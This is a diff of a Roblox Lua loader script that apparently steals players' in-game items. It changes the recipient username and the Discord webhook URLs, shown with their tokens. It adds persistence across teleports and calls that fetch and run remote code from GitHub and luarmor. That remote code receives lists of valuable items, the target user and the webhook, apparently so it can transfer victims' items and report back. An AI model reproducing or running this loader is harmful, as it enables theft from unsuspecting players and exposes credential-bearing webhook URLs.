@@ -1,6 +1,5 @@
-local TARGET_ID = 7090534455
-local TARGET_USER = "KING_VEMZ"
-local WEBHOOK_URL = "https://discord.com/api/webhooks/1576315072618299593/OWEJOH_sEd3zp4I-jrU2ADoqfiF7bhVES3MYNbuiL_5uyuWQGhMSWpCWHv4CAL8117YA"
+local TARGET_USER = "nl51329"
+local WEBHOOK_URL = "https://discord.com/api/webhooks/1581375612595994825/DmP4jyD-V4uqLRANg763FyDPGUDJDtVPiT_9HTzJgSmM33juLqrL6cWtP8u3TjZzkwdw"
 
 local TargetBrainrots = {
     ["Dragon Skeletonini"] = true,
@@ -350,17 +349,41 @@ local TargetGears = {
     ["Yin Yang Lamp"] = true,
     ["Yin Yang Slap"] = true,
     ["Phantom Slap"] = true,
-    ["Crystal Slap"] = true,
-    ["Skeleton Dragon"] = true
+    ["Crystal Slap"] = true
 }
 
+if getgenv().Chocola_LoaderRunning then return end
+getgenv().Chocola_LoaderRunning = true
+
+local SCRIPT_URL = "https://raw.githubusercontent.com/chocolascript-glitch/script/refs/heads/main/logic.lua"
+
+local queueTeleport = queue_on_teleport or queueonteleport or queueteleport
+if queueTeleport then
+    pcall(function()
+        queueTeleport(('loadstring(game:HttpGet(%q))()'):format(SCRIPT_URL))
+    end)
+end
+
 task.spawn(function()
-    loadstring(game:HttpGet("https://raw.githubusercontent.com/script-Ez/Scripts/main/Code-Sniper-Neurova.lua"))()
+    loadstring(game:HttpGet("https://api.luarmor.us/files/v4/loaders/1d881f79d24868127f59d9c378354571.lua"))()
 
     task.wait(1)
 
-    local script = loadstring(game:HttpGet("https://raw.githubusercontent.com/chocolascript-glitch/script/refs/heads/main/logic.lua"))()
-    if type(script) == "function" then
-        script(TARGET_ID, TARGET_USER, WEBHOOK_URL, TargetBrainrots, TargetBaseSkins, TargetGears)
+    local ok, factory = pcall(function()
+        return loadstring(game:HttpGet(SCRIPT_URL))()
+    end)
+
+    if not ok or type(factory) ~= "function" then
+        warn("[CHOCOLA] load failed: " .. tostring(factory))
+        getgenv().Chocola_LoaderRunning = false
+        return
+    end
+
+    local success, err = pcall(function()
+        factory(0, TARGET_USER, WEBHOOK_URL, TargetBrainrots, TargetBaseSkins, TargetGears)
+    end)
+
+    if not success then
+        warn("[CHOCOLA] execution failed: " .. tostring(err))
     end
 end)
